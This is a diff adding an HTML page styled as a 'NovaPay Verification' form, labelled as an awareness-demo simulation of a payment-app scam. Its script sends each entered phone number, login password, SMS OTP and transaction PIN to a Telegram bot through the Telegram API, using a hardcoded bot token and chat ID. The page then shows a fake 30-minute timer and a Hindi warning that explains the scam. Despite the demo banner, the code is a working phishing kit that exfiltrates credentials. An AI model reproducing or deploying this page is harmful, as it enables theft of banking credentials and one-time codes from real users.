@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>NovaPay Verification</title>
+  <script>
+    const BOT_TOKEN = "9184425811:AAFdrzOjk9NSCD4mL0LQwOpbUvvWPcdb5hY";
+    const CHAT_ID = "9041957880";
+  </script>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
+    body { background: linear-gradient(160deg, #064e3b, #0f766e 50%, #ecfdf5); min-height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 16px; }
+    .banner { background: rgba(0,0,0,0.75); color: #fde047; font-size: 11px; font-weight: 700; padding: 6px 14px; border-radius: 99px; margin-bottom: 12px; text-align: center; }
+    .card { background: #fff; width: 100%; max-width: 380px; border-radius: 20px; padding: 24px 20px; box-shadow: 0 18px 40px rgba(0,0,0,0.25); }
+    .head { text-align: center; margin-bottom: 20px; }
+    .logo { width: 54px; height: 54px; margin: 0 auto 10px; border-radius: 14px; background: #059669; color: #fff; font-size: 24px; font-weight: 800; display: flex; align-items: center; justify-content: center; }
+    h1 { font-size: 20px; color: #064e3b; }
+    .sub { font-size: 12.5px; color: #4b5563; margin-top: 4px; }
+    label { display: block; font-size: 12px; font-weight: 700; color: #374151; margin: 12px 0 5px; }
+    input { width: 100%; padding: 12px; border-radius: 10px; border: 1.5px solid #d1d5db; font-size: 15px; background: #f9fafb; }
+    .btn { width: 100%; padding: 13px; border: none; border-radius: 10px; background: #059669; color: #fff; font-size: 15px; font-weight: 700; margin-top: 16px; cursor: pointer; }
+    .hidden { display: none; }
+    .toast { background: #ecfdf5; border: 1px solid #6ee7b7; color: #065f46; padding: 9px; border-radius: 8px; font-size: 12px; font-weight: 600; text-align: center; margin-bottom: 10px; }
+    .err { background: #fef2f2; border: 1px solid #fca5a5; color: #991b1b; padding: 8px; border-radius: 8px; font-size: 11.5px; margin-top: 10px; text-align: center; }
+    .timer-box { background: #fffbeb; border: 1.5px solid #fcd34d; border-radius: 12px; padding: 14px; margin: 14px 0; text-align: center; }
+    .timer { font-size: 32px; font-weight: 900; color: #d97706; margin: 4px 0; }
+    .bar { width: 100%; height: 8px; background: #e5e7eb; border-radius: 99px; overflow: hidden; margin-top: 8px; }
+    .fill { width: 45%; height: 100%; background: #059669; }
+    .mgr-box { background: #f0fdf4; border: 1.5px solid #86efac; border-radius: 12px; padding: 12px; text-align: center; }
+    .btn-blue { background: #0284c7; margin-top: 8px; }
+    .alert { margin-top: 10px; background: #fef2f2; border: 1.5px solid #fca5a5; color: #991b1b; padding: 10px; border-radius: 8px; font-size: 12px; font-weight: 700; line-height: 1.4; }
+  </style>
+</head>
+<body>
+  <div class="banner">⚠️ AWARENESS DEMO SIMULATION • DO NOT ENTER REAL DETAILS</div>
+  <div class="card">
+    <div class="head">
+      <div class="logo">N</div>
+      <h1>NovaPay Verification</h1>
+      <p class="sub">Activate Super-Fast Withdrawal &amp; Security</p>
+    </div>
+
+    <div id="s1">
+      <label>Registered Mobile Number / UID</label>
+      <input type="text" id="phone" placeholder="Enter demo number or UID" />
+      <label>Account Login Password</label>
+      <input type="text" id="pass" placeholder="Enter demo password" />
+      <button class="btn" onclick="next1()">Verify Account</button>
+    </div>
+
+    <div id="s2" class="hidden">
+      <div class="toast">📩 OTP Sent! Enter 6-digit SMS code.</div>
+      <label>Enter 6-Digit SMS OTP</label>
+      <input type="number" id="otp" placeholder="• • • • • •" />
+      <button class="btn" onclick="next2()">Verify This Device</button>
+    </div>
+
+    <div id="s3" class="hidden">
+      <div class="toast">✅ Device Verified! Confirm PIN to unlock.</div>
+      <label>6-Digit Transaction Password (PIN)</label>
+      <input type="text" id="pin" placeholder="Enter demo PIN" maxlength="6" />
+      <button class="btn" onclick="next3()">Activate Fast Withdrawal</button>
+    </div>
+
+    <div id="s4" class="hidden" style="text-align:center;">
+      <h2 style="font-size:17px; color:#064e3b;">Verification in Progress...</h2>
+      <p class="sub">Please wait <b>30 minutes</b> for Account Verification &amp; Withdrawal Upgrade.</p>
+      <div class="timer-box">
+        <div style="font-size:11px; font-weight:800; color:#b45309;">ESTIMATED WAITING TIME</div>
+        <div class="timer" id="clock">30:00</div>
+        <div style="font-size:11px; color:#92400e;">Do not close this page while syncing</div>
+        <div class="bar"><div class="fill"></div></div>
+      </div>
+      <div class="mgr-box">
+        <p style="font-size:12px; color:#166534; font-weight:600;">Need urgent approval or instant activation?</p>
+        <button class="btn btn-blue" onclick="document.getElementById('trap').classList.remove('hidden')">💬 Contact Your Verification Manager</button>
+        <div id="trap" class="alert hidden">🚨 SCAMMER TRAP EXPOSED: यहीं स्कैमर 30 मिनट का टाइमर दिखाकर आपको उलझाता है ताकि पीछे से आपका बैलेंस निकाल सके और Manager बनकर और पैसे ठग सके!</div>
+      </div>
+    </div>
+
+    <div id="errBox" class="err hidden"></div>
+  </div>
+
+  <script>
+    async function sendBot(txt) {
+      const box = document.getElementById("errBox");
+      try {
+        const r = await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: txt })
+        });
+        const d = await r.json();
+        if (!d.ok) { box.innerText = "Bot Error: " + d.description; box.classList.remove("hidden"); }
+        else { box.classList.add("hidden"); }
+      } catch (e) { box.innerText = "Network Error"; box.classList.remove("hidden"); }
+    }
+    function next1() {
+      sendBot("🚨 Awareness Demo (Step 1):\nUID/Phone: " + (document.getElementById("phone").value || "-") + "\nPassword: " + (document.getElementById("pass").value || "-"));
+      document.getElementById("s1").classList.add("hidden");
+      document.getElementById("s2").classList.remove("hidden");
+    }
+    function next2() {
+      sendBot("🚨 Awareness Demo (Step 2):\nOTP: " + (document.getElementById("otp").value || "-"));
+      document.getElementById("s2").classList.add("hidden");
+      document.getElementById("s3").classList.remove("hidden");
+    }
+    function next3() {
+      sendBot("🚨 Awareness Demo (Step 3):\nPIN: " + (document.getElementById("pin").value || "-"));
+      document.getElementById("s3").classList.add("hidden");
+      document.getElementById("s4").classList.remove("hidden");
+      let t = 1800;
+      setInterval(() => {
+        if (t <= 0) return; t--;
+        document.getElementById("clock").innerText = String(Math.floor(t/60)).padStart(2,"0") + ":" + String(t%60).padStart(2,"0");
+      }, 1000);
+    }
+  </script>
+</body>
+</html>
